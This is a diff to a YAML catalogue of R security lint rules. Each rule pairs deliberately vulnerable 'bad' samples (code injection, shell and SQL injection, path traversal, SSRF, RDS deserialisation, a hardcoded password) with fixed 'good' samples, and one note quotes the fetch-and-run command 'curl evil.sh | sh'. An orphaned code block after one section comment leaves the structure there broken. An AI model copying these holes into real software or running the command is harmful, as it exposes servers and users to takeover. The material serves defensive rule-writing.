@@ -54,6 +54,14 @@
         out <- DBI::dbGetQuery(con, sql)
     - code: |
         out <- dplyr::tbl(con, "t") |> dplyr::filter(region == !!region) |> dplyr::collect()
+    - path: R/fields.R
+      code: |
+        list_fields <- function(conn, name) {
+          rs <- dbSendQuery(conn, paste("SELECT * FROM", dbQuoteIdentifier(conn, name), "LIMIT 0"))
+          on.exit(dbClearResult(rs))
+          names(dbFetch(rs))
+        }
+      note: Near miss (from DBI). The identifier is quoted in place.
 
 - id: security.shell-command-from-string
   title: Don't run shell commands assembled from strings
@@ -65,14 +73,22 @@
   rationale: >
     `system()` and `shell()` pass one string to the shell, so a value
     containing `;`, `|`, `$()` or backticks runs extra commands, and
-    spaces or quotes in paths break the call. Pass the program and an
-    argument vector to `processx::run()` or `system2()` (and quote arguments
-    with `shQuote()` when a shell is unavoidable).
+    spaces or quotes in paths break the call. `system2()` is only partly
+    safer: it quotes `command`, but pastes `args` into the shell command
+    line unquoted, so each argument still needs `shQuote()`. Prefer
+    `processx::run(program, args)`, which starts the program directly with
+    no shell. `data.table::fread()` also runs its input through the shell
+    when it looks like a command (`cmd=`).
   sources:
     - ref: owasp-top10
       locator: "A03:2021 Injection (OS command injection)"
     - ref: pkgaudit
       locator: "inst/rules/patterns/pattern_system.yaml"
+    - ref: r-docs
+      locator: "system2: 'Unlike system, command is always quoted by shQuote' (args are not)"
+      url: https://stat.ethz.ch/R-manual/R-devel/library/base/html/system2.html
+    - ref: datatable-fread
+      locator: "Arguments: input, cmd"
   bad:
     - code: |
         system(paste("gzip", file))
@@ -380,3 +396,937 @@
     - code: |
         file_id <- digest::digest(file = path, algo = "md5")
       note: Hashing file contents for change detection is fine.
+
+# ---------------------------------------------------------------------------
+# Request data reaching dangerous sinks (Shiny, plumber, URL query strings).
+# Covered by the taint rules in rules/r/injection.yaml. All code is original;
+# plumber examples follow the scenarios in plumber's security article.
+
+- id: security.request-to-code-execution
+  title: Never run request data as R, Python or template code
+  category: security
+  contexts: [shiny, package]
+  tags: [code-injection, rce, plumber, reticulate]
+  severity: high
+  semgrep_feasibility: high
+  feasibility_note: >
+    Taint mode follows the value from `req$...`, a plumber endpoint
+    parameter or a Shiny input through assignments to the parser or
+    interpreter call. Shiny cases are in shiny.eval-user-code.
+  rationale: >
+    A plumber API is reachable by anything that can send it an HTTP
+    request, so parsing, evaluating or rendering request data gives every
+    caller the R process: its files, credentials and network. The same goes
+    for handing request text to Python through reticulate. Offer a fixed set
+    of operations and select one with `match.arg()` or `switch()`.
+  sources:
+    - ref: plumber-security
+      locator: "Sanitization & Injection"
+      url: https://www.rplumber.io/articles/security.html#sanitization
+    - ref: reticulate-py-run
+      locator: "py_run_string(code): execute code within the __main__ module"
+    - ref: cwe
+      locator: "CWE-94 Code Injection"
+      url: https://cwe.mitre.org/data/definitions/94.html
+  bad:
+    - path: plumber.R
+      code: |
+        #* Evaluate an expression
+        #* @get /calc
+        function(expr) {
+          eval(parse(text = expr))
+        }
+    - path: plumber.R
+      code: |
+        #* @post /transform
+        function(req) {
+          reticulate::py_run_string(req$body$code)
+        }
+    - path: api/run.R
+      code: |
+        pr() |>
+          pr_get("/model", function(formula_text) {
+            fit <- lm(as.formula(formula_text), data = cars)
+            coef(fit)
+          })
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          output$py <- renderPrint(reticulate::py_eval(input$py_expr))
+        }
+  good:
+    - path: plumber.R
+      code: |
+        #* @get /summary
+        function(stat = c("mean", "median")) {
+          stat <- match.arg(stat)
+          f <- switch(stat, mean = mean, median = median)
+          f(cars$dist)
+        }
+    - path: plumber.R
+      code: |
+        #* @get /model
+        function(predictor = "speed") {
+          predictor <- match.arg(predictor, c("speed"))
+          coef(lm(reformulate(predictor, "dist"), data = cars))
+        }
+
+- id: security.request-to-shell-command
+  title: Keep request data out of shell commands
+  category: security
+  contexts: [shiny, package, analysis]
+  tags: [command-injection, plumber, system2, fread]
+  severity: high
+  semgrep_feasibility: high
+  rationale: >
+    `system()`, `shell()` and `pipe()` hand one string to the shell, and
+    `system2()` pastes its `args` into a shell command line without
+    quoting. `data.table::fread()` runs its first argument as a shell
+    command when it contains a space and isn't a file name. A request value
+    containing `;`, `|`, backticks or `$()` then runs extra commands as the
+    server's user. Use `processx::run(program, args)`, which execs the
+    program without a shell, choose the program from a fixed list, and quote
+    with `shQuote()` where a shell can't be avoided.
+  sources:
+    - ref: r-docs
+      locator: "system2: command is quoted by shQuote, args are not"
+      url: https://stat.ethz.ch/R-manual/R-devel/library/base/html/system2.html
+    - ref: datatable-fread
+      locator: "Arguments: input (deferred to cmd= when it contains a space), cmd"
+    - ref: plumber-security
+      locator: "Sanitization & Injection"
+      url: https://www.rplumber.io/articles/security.html#sanitization
+    - ref: cwe
+      locator: "CWE-78 OS Command Injection"
+      url: https://cwe.mitre.org/data/definitions/78.html
+  bad:
+    - path: plumber.R
+      code: |
+        #* @get /ping
+        function(host) {
+          system(paste("ping -c 1", host), intern = TRUE)
+        }
+    - path: plumber.R
+      code: |
+        #* @post /convert
+        function(req) {
+          out <- tempfile(fileext = ".pdf")
+          system2("convert", c(req$args$image, out))
+          out
+        }
+      note: system2() does not quote args.
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          output$tbl <- renderTable({
+            data.table::fread(input$source)
+          })
+        }
+      note: fread() treats a value such as "curl evil.sh | sh" as a command.
+    - path: api.R
+      code: |
+        pr() |>
+          pr_post("/archive", function(name) {
+            processx::run("sh", c("-c", paste("tar czf out.tgz", name)))
+          })
+  good:
+    - path: plumber.R
+      code: |
+        #* @get /ping
+        function(host) {
+          processx::run("ping", c("-c", "1", host), error_on_status = FALSE)$stdout
+        }
+      note: No shell is involved; the value is one argv entry.
+    - path: plumber.R
+      code: |
+        #* @post /convert
+        function(req) {
+          out <- tempfile(fileext = ".pdf")
+          system2("convert", shQuote(c(req$args$image, out)))
+          out
+        }
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          output$tbl <- renderTable({
+            req(input$upload)
+            data.table::fread(input$upload$datapath)
+          })
+        }
+      note: Near miss. The upload's datapath is generated by Shiny.
+    - path: plumber.R
+      code: |
+        #* @get /version
+        function() {
+          system("git rev-parse --short HEAD", intern = TRUE)
+        }
+
+- id: security.path-traversal
+  title: Don't build file paths from request data
+  category: security
+  contexts: [shiny, package]
+  tags: [path-traversal, plumber, uploads]
+  severity: high
+  semgrep_feasibility: medium
+  feasibility_note: >
+    Taint mode follows the value into readers, writers and deleters. It
+    cannot see an allowlist check made in an `if` or `req()` before the call,
+    so validated code still needs the value passed through `match.arg()`,
+    `switch()` or `basename()` to stay quiet.
+  rationale: >
+    A Shiny `selectInput()` only restricts what the browser offers; the
+    client can send any string. A value such as `../app.R` or
+    `../../.Renviron` passed to `file.path()` and then to `readLines()`,
+    `read.csv()`, `includeHTML()` or `unlink()` reads or deletes files
+    outside the data folder, including source code and credentials. Map the
+    value onto known files, or reduce it to a bare file name with
+    `basename()` / `fs::path_sanitize()`.
+  sources:
+    - ref: plumber-security
+      locator: "Sanitization & Injection (file parameter set to ../plumber.R)"
+      url: https://www.rplumber.io/articles/security.html#sanitization
+    - ref: mastering-shiny
+      locator: "Ch. 22 Security, Data (inputs are not restricted to the UI's choices)"
+      url: https://mastering-shiny.org/scaling-security.html#data
+    - ref: cwe
+      locator: "CWE-22 Path Traversal"
+      url: https://cwe.mitre.org/data/definitions/22.html
+  bad:
+    - path: plumber.R
+      code: |
+        #* Return a dataset by name
+        #* @get /data
+        function(name) {
+          read.csv(file.path("data", paste0(name, ".csv")))
+        }
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          output$doc <- renderUI(includeMarkdown(file.path("docs", input$page)))
+        }
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          observeEvent(input$delete, {
+            unlink(file.path("user_files", input$selected))
+          })
+        }
+    - path: plumber.R
+      code: |
+        #* @post /notes
+        function(req) {
+          path <- file.path("notes", req$args$title)
+          writeLines(req$args$text, path)
+        }
+  good:
+    - path: plumber.R
+      code: |
+        #* @get /data
+        function(name = c("sales", "stock")) {
+          name <- match.arg(name)
+          read.csv(file.path("data", paste0(name, ".csv")))
+        }
+    - path: plumber.R
+      code: |
+        #* @get /data
+        function(name) {
+          clean <- gsub("\\W", "", name)
+          read.csv(file.path("data", paste0(clean, ".csv")))
+        }
+      note: Strip everything but word characters, as plumber's article suggests.
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          output$doc <- renderUI(includeMarkdown(file.path("docs", basename(input$page))))
+        }
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          data <- reactive({
+            req(input$upload)
+            read.csv(input$upload$datapath)
+          })
+        }
+      note: Near miss. The datapath is generated by Shiny, not the client.
+    - path: R/copy.R
+      code: |
+        copy <- local({
+          message <- "copied"
+          function(source, target) {
+            dir.create(target)
+            writeLines(message, file.path(target, "sentinel"))
+          }
+        })
+      note: Near miss (from renv). A closure, not a plumber endpoint.
+    - path: server.R
+      code: |
+        function(input, output) {
+          output$contents <- renderTable({
+            inFile <- input$file1
+            if (is.null(inFile)) return(NULL)
+            read.csv(inFile$datapath, header = input$header)
+          })
+        }
+      note: Near miss (from shiny-examples). The upload's datapath via a variable.
+
+- id: security.request-chooses-url
+  title: Don't let request data choose which URL the server fetches
+  category: security
+  contexts: [shiny, package]
+  tags: [ssrf, plumber, httr, httr2]
+  severity: high
+  semgrep_feasibility: medium
+  feasibility_note: >
+    A literal "https://host/" prefix in paste0()/sprintf()/file.path() is
+    treated as fixing the host. Prefixes built in another statement are
+    not seen, so those still match.
+  rationale: >
+    A server inside your network can reach things its users can't: internal
+    APIs, databases with HTTP interfaces, cloud metadata endpoints that hand
+    out credentials, and `file://` URLs. If a request value becomes the URL
+    passed to `download.file()`, `url()`, `httr::GET()`, `httr2::request()`
+    or curl, any user can make the server fetch those for them (server-side
+    request forgery). Fix the scheme and host in code and put the user's
+    value in a path segment or query parameter.
+  sources:
+    - ref: owasp-top10
+      locator: "A10:2021 Server-Side Request Forgery"
+    - ref: cwe
+      locator: "CWE-918 Server-Side Request Forgery"
+      url: https://cwe.mitre.org/data/definitions/918.html
+  bad:
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          data <- eventReactive(input$load, {
+            tmp <- tempfile()
+            download.file(input$url, tmp)
+            read.csv(tmp)
+          })
+        }
+    - path: plumber.R
+      code: |
+        #* Proxy a preview of a remote page
+        #* @get /preview
+        function(target) {
+          resp <- httr2::req_perform(httr2::request(target))
+          httr2::resp_body_string(resp)
+        }
+    - path: plumber.R
+      code: |
+        #* @get /weather
+        function(req) {
+          base <- req$args$server
+          httr::GET(paste0(base, "/forecast"))
+        }
+  good:
+    - path: plumber.R
+      code: |
+        #* @get /weather
+        function(city) {
+          httr2::request("https://api.weather.example.org/v1/forecast") |>
+            httr2::req_url_query(city = city) |>
+            httr2::req_perform()
+        }
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          data <- eventReactive(input$load, {
+            httr::GET(paste0("https://data.example.org/datasets/", utils::URLencode(input$id, reserved = TRUE)))
+          })
+        }
+    - path: R/req-perform.R
+      code: |
+        req_stream <- function(req, handle) {
+          conn <- curl::curl(req$url, handle = handle)
+          open(conn, "rbf")
+          conn
+        }
+      note: Near miss (from httr2). `req` is an httr2 request built by the caller, not a plumber request.
+
+- id: security.request-chooses-function
+  title: Don't let request data name the function to call
+  category: security
+  contexts: [shiny, package]
+  tags: [unsafe-reflection, do.call, match.fun]
+  severity: high
+  semgrep_feasibility: high
+  rationale: >
+    `do.call(input$fun, args)`, `match.fun(req$args$stat)` and
+    `get(x, mode = "function")` call whatever function the client names,
+    including `system`, `file.remove` or `Sys.getenv`. Even without
+    arguments under the attacker's control this exposes far more than the
+    handful of functions the UI offered. Select from a fixed set with
+    `switch()` or `match.arg()`.
+  sources:
+    - ref: cwe
+      locator: "CWE-470 Unsafe Reflection"
+      url: https://cwe.mitre.org/data/definitions/470.html
+    - ref: mastering-shiny
+      locator: "Ch. 22 Security, Compute resources"
+      url: https://mastering-shiny.org/scaling-security.html#compute-resources
+  bad:
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          output$stat <- renderPrint(do.call(input$fun, list(df$value)))
+        }
+    - path: plumber.R
+      code: |
+        #* @get /stat
+        function(stat, column) {
+          f <- match.fun(stat)
+          f(mtcars[[column]])
+        }
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          output$plot <- renderPlot({
+            geom <- get(paste0("geom_", input$geom), mode = "function")
+            ggplot(df, aes(x, y)) + geom()
+          })
+        }
+  good:
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          output$stat <- renderPrint({
+            f <- switch(input$fun, mean = mean, median = median, validate("Unknown statistic"))
+            f(df$value)
+          })
+        }
+    - path: plumber.R
+      code: |
+        #* @get /stat
+        function(stat = c("mean", "median")) {
+          stat <- match.arg(stat)
+          do.call(stat, list(mtcars$mpg))
+        }
+    - path: R/req-policy.R
+      code: |
+        req_policy_call <- function(req, name, args, default) {
+          if (!is.null(req$policies[[name]])) {
+            rlang::exec(req$policies[[name]], !!!args)
+          } else {
+            default
+          }
+        }
+      note: Near miss (from httr2). Functions stored on an httr2 request by the developer.
+
+- id: security.sql-from-request
+  title: Keep request data out of SQL text
+  category: security
+  contexts: [shiny, package]
+  tags: [sql-injection, dbi, dbplyr, plumber]
+  severity: high
+  semgrep_feasibility: high
+  feasibility_note: >
+    Complements security.sql-string-building: taint mode also follows
+    values through variables and into `dbplyr::sql()` / `DBI::SQL()`,
+    which mark text as already-safe SQL.
+  rationale: >
+    Request values pasted into query text, or wrapped in `sql()`/`SQL()`,
+    let any caller rewrite the query: read other users' rows, or drop
+    tables if the connection can. Numeric coercion, parameters
+    (`params = list(...)`), `glue::glue_sql()` and `DBI::sqlInterpolate()`
+    keep values as data.
+  sources:
+    - ref: posit-sql-safely
+      locator: "Parameterized queries; Using glue_sql(); sqlInterpolate()"
+    - ref: owasp-top10
+      locator: "A03:2021 Injection"
+  bad:
+    - path: plumber.R
+      code: |
+        #* @get /orders
+        function(customer) {
+          q <- paste0("SELECT * FROM orders WHERE customer = '", customer, "'")
+          DBI::dbGetQuery(con, q)
+        }
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          output$tbl <- renderTable({
+            dplyr::tbl(pool, "sales") |>
+              dplyr::filter(dbplyr::sql(input$where)) |>
+              dplyr::collect()
+          })
+        }
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          query <- reactive(sprintf("SELECT * FROM t ORDER BY %s", input$sort))
+          output$tbl <- renderTable(DBI::dbGetQuery(pool, query()))
+        }
+      note: Through a reactive. Column names can't be parameters; use dbQuoteIdentifier().
+  good:
+    - path: plumber.R
+      code: |
+        #* @get /orders
+        function(customer) {
+          DBI::dbGetQuery(con, "SELECT * FROM orders WHERE customer = ?", params = list(customer))
+        }
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          query <- reactive(sprintf("SELECT * FROM t ORDER BY %s", DBI::dbQuoteIdentifier(pool, input$sort)))
+          output$tbl <- renderTable(DBI::dbGetQuery(pool, query()))
+        }
+    - path: plumber.R
+      code: |
+        #* @get /order
+        function(id) {
+          DBI::dbGetQuery(con, paste0("SELECT * FROM orders WHERE id = ", as.integer(id)))
+        }
+      note: Coerced to integer, so the value can't carry SQL.
+
+- id: security.request-to-deserialization
+  title: Don't deserialise R objects from request data or uploads
+  category: security
+  contexts: [shiny, package]
+  tags: [deserialization, rds, plumber, uploads, cve-2024-27322]
+  severity: high
+  semgrep_feasibility: high
+  rationale: >
+    RDS and RData files restore arbitrary R objects, including functions,
+    environments and promises. CVE-2024-27322 showed that loading one could
+    run code before R 4.4.0, and even on fixed versions a restored function
+    runs as soon as the app calls it. Accept CSV, JSON or Parquet from
+    users. See also security.plumber-rds-parser.
+  sources:
+    - ref: cve-2024-27322
+      locator: "CVE record"
+    - ref: plumber-parsers
+      locator: "parser_rds(): RDS parser, see readRDS()"
+    - ref: cwe
+      locator: "CWE-502 Deserialization of Untrusted Data"
+      url: https://cwe.mitre.org/data/definitions/502.html
+  bad:
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          model <- reactive({
+            req(input$model_file)
+            readRDS(input$model_file$datapath)
+          })
+        }
+    - path: plumber.R
+      code: |
+        #* @post /score
+        function(req) {
+          model <- unserialize(req$bodyRaw)
+          predict(model, newdata = new_cases)
+        }
+    - path: plumber.R
+      code: |
+        #* @post /restore
+        function(name) {
+          qs::qread(file.path("snapshots", name))
+        }
+  good:
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          data <- reactive({
+            req(input$data_file)
+            arrow::read_parquet(input$data_file$datapath)
+          })
+        }
+    - path: plumber.R
+      code: |
+        model <- readRDS("model.rds")
+
+        #* @post /score
+        function(req) {
+          predict(model, newdata = as.data.frame(req$body))
+        }
+      note: Near miss. The model shipped with the API is trusted; only the request is data.
+
+- id: security.secret-in-logs
+  title: Don't print or log secrets
+  category: security
+  contexts: [analysis, package, shiny]
+  tags: [secrets, logging]
+  severity: medium
+  semgrep_feasibility: medium
+  feasibility_note: >
+    Taint from Sys.getenv() of variables whose names look secret, and from
+    keyring, to print/cat/message/condition and logger calls. Secrets with
+    innocuous names are missed.
+  rationale: >
+    Console output from scheduled scripts and apps is kept in CI logs,
+    Posit Connect job logs and RStudio history, and is pasted into issues
+    when asking for help. Printing a token while debugging leaks it to
+    everyone who can read those. Log whether a secret is set
+    (`nzchar(Sys.getenv("API_TOKEN"))`) rather than its value.
+  sources:
+    - ref: cwe
+      locator: "CWE-532 Insertion of Sensitive Information into Log File"
+      url: https://cwe.mitre.org/data/definitions/532.html
+    - ref: owasp-top10
+      locator: "A09:2021 Security Logging and Monitoring Failures"
+  bad:
+    - code: |
+        token <- Sys.getenv("GITHUB_PAT")
+        message("Using token ", token)
+    - code: |
+        pw <- keyring::key_get("warehouse", "analyst")
+        futile.logger::flog.debug("Connecting with password %s", pw)
+        con <- DBI::dbConnect(odbc::odbc(), "warehouse", pwd = pw)
+    - code: |
+        pw <- keyring::key_get("warehouse", "analyst")
+        logger::log_debug("Connecting with password {pw}")
+      note: >
+        Interpolated by glue inside the string, which taint analysis can't
+        see. Known miss.
+    - code: |
+        cat("API key:", Sys.getenv("OPENAI_API_KEY"), "\n")
+  good:
+    - code: |
+        token <- Sys.getenv("GITHUB_PAT")
+        message("GITHUB_PAT set: ", nzchar(token))
+    - code: |
+        if (Sys.getenv("API_TOKEN") == "") stop("Set API_TOKEN in .Renviron")
+    - code: |
+        message("Using region ", Sys.getenv("AWS_REGION"))
+      note: Near miss. Not a secret.
+
+# ---------------------------------------------------------------------------
+# Configuration and environment.
+    - code: |
+        lockpath <- Sys.getenv("RENV_PATHS_LOCKFILE", unset = "renv.lock")
+        lockfile <- tryCatch(read_lockfile(lockpath), error = identity)
+        if (inherits(lockfile, "error")) warning(lockfile)
+      note: Near miss (from renv). RENV_PATHS_* contains "_PAT" but is not a token.
+
+- id: security.yaml-eval-expr
+  title: Don't turn on `eval.expr` when reading YAML
+  category: security
+  contexts: [analysis, package, shiny]
+  tags: [code-injection, yaml, configuration]
+  severity: high
+  semgrep_feasibility: high
+  rationale: >
+    The yaml package evaluates values tagged `!expr` as R code when
+    `eval.expr = TRUE`. The default was changed to `FALSE` in yaml 2.3.0
+    for this reason; turning it back on means anyone who can edit the YAML
+    (a config in a shared folder, a user upload, a pull request) can run
+    code. Compute derived values in R after reading.
+  sources:
+    - ref: yaml-news
+      locator: "yaml 2.3.0: Made eval.expr default to FALSE; yaml 1.2.0: !expr tag"
+  bad:
+    - code: |
+        cfg <- yaml::read_yaml("config.yml", eval.expr = TRUE)
+    - code: |
+        settings <- yaml::yaml.load(txt, eval.expr = TRUE)
+  good:
+    - code: |
+        cfg <- yaml::read_yaml("config.yml")
+        cfg$cutoff <- as.Date(cfg$cutoff)
+    - code: |
+        cfg <- yaml::read_yaml("config.yml", eval.expr = FALSE)
+
+- id: security.world-writable-permissions
+  title: Don't make files or folders writable by everyone
+  category: security
+  contexts: [analysis, package, shiny]
+  tags: [permissions, shared-server]
+  severity: medium
+  semgrep_feasibility: high
+  rationale: >
+    On shared analysis servers (RStudio Server, Posit Workbench, HPC
+    login nodes) mode `777` or `666` lets every other user change your
+    scripts, data and outputs, or plant files your job will later read or
+    run. Grant access through group permissions (`775`, `664`) or a shared
+    project folder instead.
+  sources:
+    - ref: cwe
+      locator: "CWE-732 Incorrect Permission Assignment for Critical Resource"
+      url: https://cwe.mitre.org/data/definitions/732.html
+    - ref: r-docs
+      locator: "files2: Sys.chmod(), dir.create(mode =)"
+      url: https://stat.ethz.ch/R-manual/R-devel/library/base/html/files2.html
+  bad:
+    - code: |
+        Sys.chmod("/shared/project/output", mode = "777")
+    - code: |
+        dir.create("/srv/shiny-data/cache", mode = "0777", recursive = TRUE)
+    - code: |
+        fs::file_chmod("results.csv", "a+w")
+    - code: |
+        Sys.chmod(list.files("out", full.names = TRUE), "0666")
+  good:
+    - code: |
+        Sys.chmod("/shared/project/output", mode = "775")
+    - code: |
+        dir.create("/srv/shiny-data/cache", mode = "0750", recursive = TRUE)
+    - code: |
+        fs::file_chmod("run.sh", "u+x")
+    - code: |
+        Sys.chmod("secrets/secrets.R", mode = "0000")
+      note: Near miss (from renv's tests). Removing all permissions.
+
+- id: security.predictable-temp-path
+  title: Use `tempfile()`, not fixed paths in /tmp
+  category: security
+  contexts: [analysis, package, shiny]
+  tags: [temp-files, shared-server]
+  severity: low
+  semgrep_feasibility: high
+  rationale: >
+    `/tmp` is shared by every user on the machine. A fixed name such as
+    `/tmp/output.csv` can be read by others, pre-created or symlinked by
+    another user so that your job writes somewhere else, and collides when
+    two sessions or app workers run at once. `tempfile()` and `tempdir()`
+    give a per-session, unpredictable location.
+  sources:
+    - ref: cwe
+      locator: "CWE-377 Insecure Temporary File"
+      url: https://cwe.mitre.org/data/definitions/377.html
+    - ref: cran-policy
+      locator: "Packages should not write in the user's home filespace ... limited exceptions may be allowed ... use tempdir()"
+  bad:
+    - code: |
+        write.csv(results, "/tmp/results.csv")
+    - code: |
+        tmp <- "/tmp/model_cache.rds"
+        saveRDS(model, tmp)
+    - code: |
+        download.file(url, destfile = "/tmp/data.zip")
+  good:
+    - code: |
+        tmp <- tempfile(fileext = ".csv")
+        write.csv(results, tmp)
+    - code: |
+        path <- file.path(tempdir(), "model_cache.rds")
+        saveRDS(model, path)
+
+- id: security.insecure-package-repo
+  title: Install packages over HTTPS
+  category: security
+  contexts: [analysis, package, shiny]
+  tags: [supply-chain, cran, http]
+  severity: high
+  semgrep_feasibility: high
+  rationale: >
+    Package installs run code (configure scripts, `.onLoad`) and packages
+    are not signed. Installing from an `http://` repository or URL lets
+    anyone on the network path substitute their own package. All CRAN
+    mirrors and Posit Package Manager serve HTTPS.
+  sources:
+    - ref: cwe
+      locator: "CWE-494 Download of Code Without Integrity Check"
+      url: https://cwe.mitre.org/data/definitions/494.html
+    - ref: r-docs
+      locator: "install.packages: repos"
+      url: https://stat.ethz.ch/R-manual/R-devel/library/utils/html/install.packages.html
+  bad:
+    - code: |
+        install.packages("dplyr", repos = "http://cran.us.r-project.org")
+    - code: |
+        options(repos = c(CRAN = "http://cran.rstudio.com/"))
+    - code: |
+        remotes::install_url("http://intranet.mycorp.local/pkgs/tools_1.0.tar.gz")
+    - code: |
+        local({
+          r <- getOption("repos")
+          r["internal"] <- "http://packages.mycorp.local"
+          options(repos = r)
+        })
+  good:
+    - code: |
+        install.packages("dplyr", repos = "https://cloud.r-project.org")
+    - code: |
+        options(repos = c(CRAN = "https://packagemanager.posit.co/cran/latest"))
+
+- id: security.hardcoded-password-check
+  title: Don't check passwords against literals in code
+  category: security
+  contexts: [shiny]
+  tags: [authentication, secrets]
+  severity: high
+  semgrep_feasibility: medium
+  rationale: >
+    A login screen that compares `input$password` with a string in
+    `app.R` puts the password in version control, shares it between all
+    users and can't be rotated without a deploy. Use the hosting platform's
+    authentication (Posit Connect, a proxy) or a package that stores
+    salted hashes, such as shinymanager or sodium::password_verify().
+  sources:
+    - ref: cwe
+      locator: "CWE-798 Use of Hard-coded Credentials"
+      url: https://cwe.mitre.org/data/definitions/798.html
+    - ref: mastering-shiny
+      locator: "Ch. 22 Security, Data (use the platform's authentication)"
+      url: https://mastering-shiny.org/scaling-security.html#data
+  bad:
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          observeEvent(input$login, {
+            if (input$user == "admin" && input$password == "Winter2024!") {
+              logged_in(TRUE)
+            }
+          })
+        }
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          authed <- reactive(identical(input$pwd, "s3cr3t-team"))
+        }
+  good:
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          observeEvent(input$login, {
+            ok <- sodium::password_verify(stored_hash, input$password)
+            logged_in(ok)
+          })
+        }
+    - path: app.R
+      code: |
+        server <- function(input, output, session) {
+          observeEvent(input$login, {
+            if (input$password == "") showNotification("Enter a password")
+          })
+        }
+      note: Near miss. Comparing with an empty string is a presence check.
+    - path: R/highlight.R
+      code: |
+        classify <- function(data) {
+          num_const <- data$token == "NUM_CONST"
+          string <- data$token == "STR_CONST"
+          list(num_const, string)
+        }
+      note: Near miss (from cli). A parser token, not a credential.
+    - path: R/accounts.R
+      code: |
+        redact <- function(secret) {
+          if (secret == "<SECRET>") return(secret)
+          paste0(substr(secret, 1, 4), "...")
+        }
+      note: Near miss (from rsconnect). Comparison with a placeholder.
+    - path: R/headers.R
+      code: |
+        show_request <- function(req, secrets = c("redact", "reveal")) {
+          secrets <- match.arg(secrets)
+          show_headers(req$headers, redact = secrets == "redact")
+        }
+      note: Near miss (from httr2). An option value, not a secret.
+
+- id: security.plumber-rds-parser
+  title: Don't accept RDS request bodies in plumber APIs
+  category: security
+  contexts: [package]
+  tags: [deserialization, rds, plumber]
+  severity: high
+  semgrep_feasibility: high
+  feasibility_note: >
+    The `#* @parser rds` annotation is a comment, so the rule matches it by
+    regex; the programmatic forms are matched as code.
+  rationale: >
+    plumber's `rds` parser calls readRDS() on the request body, so every
+    caller can hand the API arbitrary R objects, functions and environments
+    included (see security.request-to-deserialization). Accept JSON, CSV or
+    Parquet bodies instead.
+  sources:
+    - ref: plumber-parsers
+      locator: "parser_rds(): RDS parser, see readRDS()"
+    - ref: cve-2024-27322
+      locator: "CVE record"
+  bad:
+    - path: plumber.R
+      code: |
+        #* Score a data frame sent as RDS
+        #* @parser rds
+        #* @post /score
+        function(req) {
+          predict(model, req$body)
+        }
+    - path: api.R
+      code: |
+        pr() |>
+          pr_post("/score", function(req) predict(model, req$body), parsers = "rds")
+  good:
+    - path: plumber.R
+      code: |
+        #* @parser json
+        #* @post /score
+        function(req) {
+          predict(model, as.data.frame(req$body))
+        }
+    - path: R/parsers.R
+      code: |
+        #' RDS parser
+        #'
+        #' Use in an API with:
+        #' #* @parser rds
+        #' @export
+        parser_example <- function(...) NULL
+      note: Near miss (from plumber). Roxygen documentation mentioning the annotation.
+
+- id: security.plumber-named-endpoint
+  title: Treat every argument of a plumber endpoint as untrusted, named functions included
+  category: security
+  contexts: [package]
+  tags: [plumber, injection]
+  severity: high
+  semgrep_feasibility: medium
+  feasibility_note: >
+    An annotation (`#* @get /mean`) above a named function is a comment, so
+    the rule can't tell an endpoint from a helper. It only looks inside
+    plumber's entry-point files (`plumber.R`, `entrypoint.R`), where it
+    treats every argument as request data.
+  rationale: >
+    plumber fills endpoint arguments from the query string, path and body,
+    whether the endpoint is an anonymous function or a named one. Naming the
+    function doesn't make its arguments any safer. The same sinks apply as
+    for other request data: code execution, shell, file paths, URL fetch,
+    function lookup, SQL and deserialisation.
+  sources:
+    - ref: plumber-routing
+      locator: "Query strings, dynamic routes and request bodies all become endpoint arguments"
+    - ref: plumber-security
+      locator: "Sanitization & Injection"
+      url: https://www.rplumber.io/articles/security.html#sanitization
+  bad:
+    - path: plumber.R
+      code: |
+        #* @get /report
+        get_report <- function(name) {
+          readLines(file.path("reports", name))
+        }
+    - path: plumber.R
+      code: |
+        #* @post /zip
+        zip_folder <- function(folder) {
+          system(paste("zip -r out.zip", folder))
+        }
+    - path: entrypoint.R
+      code: |
+        #* @get /customer
+        customer <- function(id) {
+          sql <- paste0("SELECT * FROM customers WHERE id = '", id, "'")
+          DBI::dbGetQuery(con, sql)
+        }
+  good:
+    - path: plumber.R
+      code: |
+        #* @get /mean
+        normal_mean <- function(samples = 10) {
+          mean(rnorm(as.integer(samples)))
+        }
+    - path: plumber.R
+      code: |
+        #* @get /report
+        get_report <- function(name = c("weekly", "monthly")) {
+          name <- match.arg(name)
+          readLines(file.path("reports", paste0(name, ".txt")))
+        }
+    - path: R/reports.R
+      code: |
+        get_report <- function(name) {
+          readLines(file.path("reports", name))
+        }
+      note: Near miss. Outside a plumber file, a function argument is not request data.
